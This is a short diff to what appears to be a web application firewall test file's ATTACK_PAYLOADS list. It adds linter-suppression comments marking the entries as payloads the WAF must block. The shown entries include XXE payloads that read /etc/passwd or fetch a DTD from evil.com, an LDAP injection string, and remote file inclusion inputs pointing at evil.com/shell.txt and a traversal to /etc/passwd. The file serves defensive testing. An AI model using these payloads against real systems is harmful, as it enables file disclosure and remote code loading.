@@ -64,6 +64,7 @@ ATTACK_PAYLOADS = {
     ],
     "xxe": [
         "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><root>&xxe;</root>",
+        # slopless-disable-next-line VBC-034 -- XXE attack payload the WAF must block, not a link
         "<?xml version=\"1.0\"?><!DOCTYPE data [<!ENTITY test SYSTEM \"http://evil.com/evil.dtd\">]><data>&test;</data>"
     ],
     "xpath": [
@@ -87,6 +88,7 @@ ATTACK_PAYLOADS = {
         "*)(&(|(userPassword=*))"
     ],
     "rfi": [
+        # slopless-disable-next-line VBC-034 -- RFI attack payload the WAF must block, not a link
         "http://evil.com/shell.txt",
         "http://localhost/../../etc/passwd"
     ]
